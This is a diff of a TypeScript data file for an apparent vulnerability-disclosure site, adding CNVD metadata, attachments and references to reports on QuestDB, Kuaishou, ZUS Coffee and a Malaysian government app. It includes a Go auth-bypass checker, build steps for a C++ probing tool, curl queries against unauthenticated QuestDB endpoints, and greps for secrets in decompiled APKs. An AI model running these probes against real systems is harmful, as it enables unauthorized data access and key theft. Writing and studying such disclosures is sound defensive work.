@@ -18,8 +18,32 @@ export const cases: VulnerabilityCase[] = [
     target: 'QuestDB',
     country: '中国',
     cnvdId: 'CNVD-2026-13173',
+    cnvdLifecycle: {
+      published: '2026-02-14',
+      submitted: '2026-02-26',
+      archived: '2026-03-10',
+      vector: 'AV:N/AC:L/Au:N/C:P/I:N/A:N'
+    },
     originalUrl: '../case/20260310-CNVD-2026-1317.html',
     framework: 'QuestDB',
+    attachments: [
+      {
+        label: 'QuestDB 安全漏洞综合评估报告.pdf',
+        url: 'assets/QuestDB 安全漏洞综合评估报告.pdf',
+        type: 'pdf',
+        description: '综合技术评估与安全审计完整 PDF 报告'
+      },
+      {
+        label: 'questdb_vuln.pdf',
+        url: 'assets/questdb/questdb_vuln.pdf',
+        type: 'pdf',
+        description: '2026-02-14 QuestDB 认证绕过与风险研究原始报告'
+      }
+    ],
+    references: [
+      { label: 'CNVD-2026-13173 验证工具仓库 (GitHub)', url: 'https://github.com/ctkqiang/CNVD-2026-1317' },
+      { label: '国家信息安全漏洞共享平台 (CNVD)', url: 'https://www.cnvd.org.cn/' }
+    ],
     reportSections: [
       {
         heading: '善意声明',
@@ -51,14 +75,15 @@ export const cases: VulnerabilityCase[] = [
             headers: ['属性', '详情'],
             rows: [
               ['漏洞编号', 'CNVD-2026-13173'],
-              ['漏洞类型', '未授权访问 / 认证绕过'],
-              ['影响组件', 'QuestDB HTTP Server (端口 9000)'],
-              ['CVSS 评分', '8.6 (High)'],
-              ['攻击复杂度', '低 (Low)'],
-              ['所需权限', '无 (None)'],
-              ['用户交互', '无需 (None)'],
-              ['影响范围', '所有配置 http.security=true 但未验证其有效性的实例'],
-              ['修复状态', '官方已发布修复补丁']
+              ['漏洞类型', '未授权访问漏洞 / 认证配置失效'],
+              ['影响产品', 'QuestDB HTTP Server (端口 9000)'],
+              ['CNVD 危害级别', '中 (AV:N/AC:L/Au:N/C:P/I:N/A:N)'],
+              ['公开日期', '2026-02-14'],
+              ['报送日期', '2026-02-26'],
+              ['CNVD 收录日期', '2026-03-10'],
+              ['攻击复杂度', '低 (Low) · 无需权限与用户交互'],
+              ['影响范围', '配置 http.security=true 但认证未生效或未鉴权的实例'],
+              ['修复状态', '已通过 CNVD 负责任披露并完成收录归档']
             ]
           },
           {
@@ -173,81 +198,69 @@ curl -s "http://<TARGET>:9000/exec?query=SELECT+*+FROM+telemetry_events LIMIT+10
         contents: [
           {
             type: 'subheading',
-            text: '3.1 工具项目结构'
+            text: '3.1 历史验证工具结构（C++ 中文宏版本 + Go 只读验证器）'
           },
           {
             type: 'paragraph',
-            text: '为系统验证 QuestDB 认证绕过漏洞，使用 Go 语言开发了专用的 PoC 验证工具。该工具模拟了多种认证场景，包括无认证、错误凭证、空凭证和畸形认证头，所有测试用例均成功绕过认证。'
+            text: '本研究包含两套配套的授权验证程序：一是 2026-03-10 CNVD-2026-13173 报告中的 C++11 / libcurl 验证工具（采用中文关键字宏风格编写，仓库地址 github.com/ctkqiang/CNVD-2026-1317）；二是 2026-02-14 初始研究中的 Go 语言只读认证检测程序（case/questdb/questdb_vuln/main.go），覆盖无认证头、错误 Basic 凭证、空凭证、畸形 Basic 头等 8 种对照场景。'
           },
           {
             type: 'code',
-            code: `questdb-auth-bypass/
-├── cmd/
-│   └── questdb-poc/
-│       └── main.go          # 主入口：测试运行器
-├── internal/
-│   ├── scanner/
-│   │   └── scanner.go       # 端口扫描与服务识别
-│   ├── authcheck/
-│   │   └── bypass.go        # 认证绕过检测逻辑
-│   └── report/
-│       └── reporter.go      # 测试报告生成
-├── pkg/
-│   └── questdb/
-│       ├── client.go         # QuestDB HTTP 客户端
-│       └── types.go          # 数据类型定义
-├── configs/
-│   └── targets.yaml         # 扫描目标配置
-├── go.mod
-└── README.md`,
+            code: `CNVD-2026-13173/
+├── inject.cc          # 主测试工具（C++11 + libcurl，中文宏风格）
+├── README.md          # 项目说明文档
+└── hosts.txt          # 授权测试目标主机列表（可选）
+
+questdb_vuln/
+├── go.mod             # Go 模块定义
+└── main.go            # 8 场景只读认证对照验证器 (SELECT 1)`,
             language: 'text'
           },
           {
             type: 'subheading',
-            text: '3.2 核心 PoC 代码'
+            text: '3.2 只读认证对照验证核心逻辑（Go）'
           },
           {
             type: 'code',
             code: `package main
 
 import (
+\t"encoding/json"
 \t"fmt"
-\t"io/ioutil"
+\t"io"
 \t"net/http"
 \t"time"
 )
 
-func testAuth(url string, authHeader string) (int, string) {
-\tclient := &http.Client{Timeout: 5 * time.Second}
-\treq, _ := http.NewRequest("GET", url+\`/exec?query=SELECT+1\`, nil)
-\tif authHeader != "" {
-\t\treq.Header.Set("Authorization", authHeader)
-\t}
-\tresp, err := client.Do(req)
-\tif err != nil {
-\t\treturn 0, err.Error()
-\t}
-\tdefer resp.Body.Close()
-\tbody, _ := ioutil.ReadAll(resp.Body)
-\treturn resp.StatusCode, string(body)
+type TestCase struct {
+\tName       string
+\tSetAuth    func(req *http.Request)
+\tExpectAuth bool // 启用认证后预期返回 401
 }
 
-func main() {
-\ttarget := "http://<TARGET>:9000"
-\ttests := []struct {
-\t\tname   string
-\t\tauth   string
-\t}{
-\t\t{"无认证头", ""},
-\t\t{"Basic错误密码", "Basic YWRtaW46d3Jvbmc="},
-\t\t{"Basic空凭据", "Basic Og=="},
-\t\t{"畸形Basic头", "Basic !!!invalid!!!"},
-\t\t{"空Authorization头", "Bearer "},
+var tests = []TestCase{
+\t{Name: "无认证头", SetAuth: func(req *http.Request) {}, ExpectAuth: true},
+\t{Name: "Basic 错误密码 (admin:wrong)", SetAuth: func(req *http.Request) { req.SetBasicAuth("admin", "wrong") }, ExpectAuth: true},
+\t{Name: "Basic 空用户名密码 (:)", SetAuth: func(req *http.Request) { req.SetBasicAuth("", "") }, ExpectAuth: true},
+\t{Name: "Basic 默认凭据对照 (admin:quest)", SetAuth: func(req *http.Request) { req.SetBasicAuth("admin", "quest") }, ExpectAuth: false},
+\t{Name: "畸形 Basic 头 (Basic abc1234567890)", SetAuth: func(req *http.Request) { req.Header.Set("Authorization", "Basic abc1234567890") }, ExpectAuth: true},
+\t{Name: "空 Authorization 头", SetAuth: func(req *http.Request) { req.Header.Set("Authorization", "") }, ExpectAuth: true},
+}
+
+func checkEndpoint(baseURL string, tc TestCase) {
+\treq, _ := http.NewRequest("GET", baseURL+"/exec?query=SELECT+1", nil)
+\ttc.SetAuth(req)
+\tclient := &http.Client{Timeout: 5 * time.Second}
+\tresp, err := client.Do(req)
+\tif err != nil {
+\t\tfmt.Printf("[%s] 请求失败: %v\\n", tc.Name, err)
+\t\treturn
 \t}
-\tfor _, t := range tests {
-\t\tstatus, _ := testAuth(target, t.auth)
-\t\tfmt.Printf("[%s] 状态码: %d (认证绕过: %v)\\n", t.name, status, status == 200)
-\t}
+\tdefer resp.Body.Close()
+\tbody, _ := io.ReadAll(resp.Body)
+\tvar payload map[string]any
+\thasDataset := resp.StatusCode == http.StatusOK && json.Unmarshal(body, &payload) == nil && payload["dataset"] != nil
+\tfmt.Printf("[%s] HTTP %d | 返回数据集: %v\\n", tc.Name, resp.StatusCode, hasDataset)
 }`,
             language: 'go'
           },
@@ -287,69 +300,57 @@ func main() {
         contents: [
           {
             type: 'subheading',
-            text: '4.1 环境准备'
+            text: '4.1 环境要求与依赖安装'
           },
           {
             type: 'info-box',
             icon: 'fa-info-circle',
-            text: '运行 PoC 工具需要 Go 1.21 或更高版本。请确保已安装 Go 编译器并配置好 GOPATH。建议在隔离的测试环境中运行，避免对生产系统造成影响。'
+            text: 'C++ 验证工具需 GCC/G++（支持 C++11 标准）与 libcurl 开发库；Go 只读对照工具需 Go 1.21+。请仅在隔离实验室或书面授权测试环境中运行。'
           },
           {
             type: 'subheading',
-            text: '4.2 编译与安装'
+            text: '4.2 获取与编译'
           },
           {
             type: 'code',
-            code: `# 克隆项目
-git clone https://github.com/example/questdb-auth-bypass.git
-cd questdb-auth-bypass
+            code: `# 安装编译依赖 (Ubuntu/Debian)
+sudo apt update && sudo apt install g++ libcurl4-openssl-dev
 
-# 编译
-go build -o questdb-poc ./cmd/questdb-poc/
+# macOS (Homebrew)
+brew install gcc curl
 
-# 验证编译结果
-./questdb-poc --version
-
-# 安装到 GOPATH/bin
-go install ./cmd/questdb-poc/`,
+# 克隆官方研究仓库并编译 C++ 工具
+git clone https://github.com/ctkqiang/CNVD-2026-1317.git
+cd CNVD-2026-1317
+g++ -o inject inject.cc -lcurl -std=c++11 -O2 -Wall -Wextra`,
             language: 'bash'
           },
           {
             type: 'subheading',
-            text: '4.3 命令行参数'
+            text: '4.3 命令行参数说明'
           },
           {
             type: 'table',
             headers: ['参数', '类型', '默认值', '说明'],
             rows: [
-              ['-t, --target', 'string', '', '目标 QuestDB 地址（必填），格式：http://host:port'],
-              ['-p, --ports', 'string', '9000,8812,9009', '扫描端口列表，逗号分隔'],
-              ['--timeout', 'int', '5', 'HTTP 请求超时时间（秒）'],
-              ['--threads', 'int', '10', '并发扫描线程数'],
-              ['-o, --output', 'string', 'report.json', '测试报告输出路径'],
-              ['--format', 'string', 'json', '报告格式：json / html / markdown'],
-              ['-v, --verbose', 'bool', 'false', '显示详细输出'],
-              ['--auth-test', 'bool', 'true', '执行认证绕过测试'],
-              ['--sql-test', 'bool', 'false', '执行 SQL 注入测试']
+              ['-f, --file', 'string', 'localhost', '指定包含授权测试目标主机列表的文件路径'],
+              ['-l, --loop', 'int | inf', '1', '指定循环执行次数（支持正整数或 inf 模式）']
             ]
           },
           {
             type: 'subheading',
-            text: '4.4 使用示例'
+            text: '4.4 授权环境验证示例'
           },
           {
             type: 'code',
-            code: `# 基本用法：测试单个目标
-./questdb-poc -t http://192.168.1.100:9000
+            code: `# 对本地测试实例执行单次认证检查
+./inject -f hosts.txt -l 1
 
-# 完整测试：认证绕过 + SQL 注入
-./questdb-poc -t http://192.168.1.100:9000 --auth-test --sql-test -v
+# 使用默认 localhost 目标执行 3 次对照验证
+./inject -l 3
 
-# 批量扫描：从文件读取目标列表
-./questdb-poc -t targets.txt --threads 20 -o results.html --format html
-
-# 自定义端口与超时
-./questdb-poc -t http://10.0.0.1:9000 -p 9000,8812 --timeout 10`,
+# 运行 Go 只读认证绕过检测器
+go run ./case/questdb/questdb_vuln/main.go`,
             language: 'bash'
           },
           {
@@ -524,8 +525,16 @@ curl -s "http://<TARGET_IP>:9000/exec?query=COPY+(SELECT+*+FROM+users)+TO+'/tmp/
     ],
     target: '快手',
     country: '中国',
-    originalUrl: '',
+    originalUrl: '../case/快手/20250430-a3VhaXNob3UK.html',
     framework: 'Android (Java/Kotlin)',
+    attachments: [
+      {
+        label: '快手移动应用安全漏洞分析报告.pdf',
+        url: 'assets/kuaishou/report.pdf',
+        type: 'pdf',
+        description: '2025-04-30 原始完整安全审计 PDF 报告（1.1 MB）'
+      }
+    ],
     reportSections: [
       {
         heading: '善意声明',
@@ -656,6 +665,37 @@ cat kuaishou_decompiled/res/values/strings.xml | grep -iE "(key|secret|token|ak|
             type: 'warning-box',
             icon: 'fa-exclamation-triangle',
             text: '以上 8 个 API 密钥均为硬编码，可通过 APK 反编译直接提取。攻击者获取这些密钥后可滥用地图服务、劫持推送通道、伪造卡券，建议立即吊销并轮换所有泄露的密钥。'
+          },
+          {
+            type: 'subheading',
+            text: '3.2 不安全通信协议与证书配置缺陷'
+          },
+          {
+            type: 'paragraph',
+            text: '除硬编码密钥外，动态与静态通信审计还发现了三类传输层安全隐患：部分资源拉取接口仍明文使用 HTTP 协议（如 http://bd-origin.pull.yximgs.com），存在中间人劫持与内容篡改风险；vivo 推送接口证书主机名（push.vivo.com）与通配证书（*.vivo.com.cn）不匹配；部分内部端点存在自签名证书与未严格校验 SSL/TLS 证书链的情况。'
+          },
+          {
+            type: 'list',
+            items: [
+              '部分接口未强制启用 HTTPS，如 http://bd-origin.pull.yximgs.com 明文传输',
+              'vivo 推送端点出现 SSL CertificateError：hostname push.vivo.com 与 *.vivo.com.cn 不匹配',
+              '存在自签名证书未通过受信 CA 认证及客户端证书校验不足的风险'
+            ]
+          },
+          {
+            type: 'subheading',
+            text: '3.3 Smali 调试信息与敏感接口残留'
+          },
+          {
+            type: 'paragraph',
+            text: '在反编译后的 Smali 字节码中，发现明文保留了敏感凭据字段名及第三方 OAuth 用户信息拼接模板，降低了逆向人员定位敏感鉴权逻辑的成本。'
+          },
+          {
+            type: 'code',
+            code: `# Smali 敏感常量与调试残留片段（已脱敏）
+const-string v3, "access_key"
+const-string v1, "https://api.weixin.qq.com/sns/userinfo?access_token=%s&openid=%s"`,
+            language: 'text'
           }
         ]
       },
@@ -873,7 +913,15 @@ curl -s "https://push.vivo.com/api/v1/notify?key=a71e4cd2-3**********" \\
     target: 'Cyart.net',
     country: '中国',
     cnvdId: 'CNVD-C-2025-175237',
-    originalUrl: '',
+    originalUrl: '../case/20250331-Y3lhcnQubmV0Cg==.html',
+    references: [
+      { label: 'OWASP Top 10: A01 Broken Access Control', url: 'https://owasp.org/www-project-top-ten/' },
+      { label: 'CVSS v3.1 评分规范 (FIRST)', url: 'https://www.first.org/cvss/v3.1/specification-document' },
+      { label: 'Laravel 官方安全最佳实践', url: 'https://laravel.com/docs/security' },
+      { label: 'Redis 安全加固指南', url: 'https://redis.io/topics/security' },
+      { label: 'NVD: CVE-2019-3778', url: 'https://nvd.nist.gov/vuln/detail/CVE-2019-3778' },
+      { label: 'NVD: CVE-2017-7240', url: 'https://nvd.nist.gov/vuln/detail/CVE-2017-7240' }
+    ],
     framework: 'Laravel',
     reportSections: [
       {
@@ -1952,6 +2000,7 @@ int main() {
     id: 'zus-coffee-leak',
     title: 'ZUS Coffee 移动应用源码泄露',
     date: '2025-03-26',
+    updatedDate: '2025-12-09',
     severity: 'high',
     cvss: 8.9,
     description: '通过 APK 反编译分析，发现应用源码结构完全暴露，可能导致业务逻辑泄露和安全机制被绕过。',
@@ -1963,7 +2012,7 @@ int main() {
     ],
     target: 'ZUS Coffee',
     country: '马来西亚',
-    originalUrl: '',
+    originalUrl: '../case/20250326-enVzY29mZmVl.html',
     framework: 'Flutter / Dart',
     reportSections: [
       {
@@ -2030,6 +2079,16 @@ int main() {
               { icon: 'fa-network-wired', title: 'API 端点泄露', desc: '提取到 v1/v3 接口完整路径，涵盖余额、购物车、结账、用户、认证等核心业务', color: 'purple' },
               { icon: 'fa-users', title: '用户数据泄露', desc: 'WordPress REST API 公开暴露用户信息，可被用于定向钓鱼和身份冒用', color: 'blue' }
             ]
+          },
+          {
+            type: 'subheading',
+            text: '1.4 漏洞报告提交证明'
+          },
+          {
+            type: 'image',
+            src: 'assets/20250324-24f24c-email.png',
+            alt: 'ZUS Coffee 漏洞报告负责任披露邮件提交记录',
+            caption: '图 1-1：遵循负责任披露原则提交安全审计报告的邮件存证（2025-12-09 完成环境变量与 WordPress 风险补充修订）'
           }
         ]
       },
@@ -3033,8 +3092,35 @@ await storage.delete(key: 'api_token');`
     target: 'MYJPJ (myjpj.jpj.gov.my)',
     country: '马来西亚',
     cnvdId: 'CNVD-C-2025-176294',
-    originalUrl: '',
+    originalUrl: '../case/20250324-24f24c.html',
     framework: 'Flutter / Laravel',
+    attachments: [
+      {
+        label: 'MYJPJ 安全审计完整报告 (report.pdf)',
+        url: 'assets/jpj/report.pdf',
+        type: 'pdf',
+        description: '包含 CVE-2021-3129 评估与完整审计证据的官方 PDF 报告（1.2 MB）'
+      },
+      {
+        label: '脱敏扫描与分析日志 (output.log)',
+        url: 'assets/jpj/output.log',
+        type: 'log',
+        description: '原始渗透测试与框架指纹识别日志记录'
+      }
+    ],
+    references: [
+      { label: 'NVD: CVE-2021-3129 (Laravel Ignition RCE)', url: 'https://nvd.nist.gov/vuln/detail/CVE-2021-3129' },
+      { label: 'Laravel Official Documentation', url: 'https://laravel.com/' },
+      { label: '马来西亚个人数据保护法 (PDPA 2010)', url: 'https://www.pdp.gov.my/' }
+    ],
+    researcherQuote: {
+      quote: '这个应用程序绝对是安全漏洞的集大成者……',
+      points: [
+        '开发团队对基础安全与调试代码清理意识严重缺失',
+        '明文日志直接暴露公民身份证件、住址、车牌与 Bearer Token，无视用户隐私保护原则',
+        '同时触犯马来西亚 PDPA 2010 多项核心合规条款，急需立即整改'
+      ]
+    },
     reportSections: [
       {
         heading: '善意声明',
@@ -3467,6 +3553,41 @@ void main() {
             type: 'info-box',
             icon: 'fa-shield-heart',
             text: '本报告已于 2025-03-20 通过 CNVD 提交至 MYJPJ 官方（CNVD-C-2025-176294），并在 2025-04-15 完成 CNVD 归档。希望 JPJ 能够认真对待此次披露，推动马来西亚政府应用安全水平的整体提升。'
+          }
+        ]
+      },
+      {
+        heading: '九、后端框架审计附录：CVE-2021-3129 风险评估',
+        icon: 'fa-server',
+        accent: '#8e44ad',
+        contents: [
+          {
+            type: 'paragraph',
+            text: '在 2025 年 6 月补充的 Web 侧外围架构评估中，对 myjpj.jpj.gov.my（IP: 110.159.245.15）开展了非侵入式框架指纹与 CVE-2021-3129（Laravel < 8.4.2 Ignition Debug Mode RCE，CVSS 9.8）暴露面核查。'
+          },
+          {
+            type: 'table',
+            headers: ['检测维度', '观察结果与技术评估'],
+            rows: [
+              ['Web 框架与代理', '确认为 Laravel PHP Framework（Cookie 含 laravel_session 与 XSRF-TOKEN），前端部署 F5 BIG-IP 负载均衡'],
+              ['安全响应头', '已配置 Strict-Transport-Security、X-Frame-Options 与 Content-Security-Policy，基础防护良好'],
+              ['Debug Mode 可见性', '生产主域当前未暴露 Ignition stack trace、/_ignition/execute-solution 或 .env 文件'],
+              ['Cookie 安全标志', '已标记 HttpOnly 与 Secure 属性，存在 XSRF-TOKEN 表单防伪造机制'],
+              ['潜在风险判断', '评级：中度潜在风险 — 主站已关闭 Debug，但需严防测试环境、开发分支或隐藏子域开启 APP_DEBUG=true 引发 CVE-2021-3129 风险']
+            ]
+          },
+          {
+            type: 'subheading',
+            text: '9.1 面向维护方的后端加固建议'
+          },
+          {
+            type: 'list',
+            items: [
+              '核查所有生产与预发布环境的 .env，确保 APP_DEBUG=false 且不存在测试子域暴露',
+              '将 Laravel 框架升级至受支持的安全版本（≥ 8.4.2 以上），彻底消除 Ignition 历史漏洞根源',
+              '在 F5 BIG-IP / WAF 层拦截指向 _ignition/ 与异常 solution_class 参数的探测请求',
+              '为全部认证 Cookie 增补 SameSite=Strict，并结合蜜罐监控自动化扫描探测行为'
+            ]
           }
         ]
       }
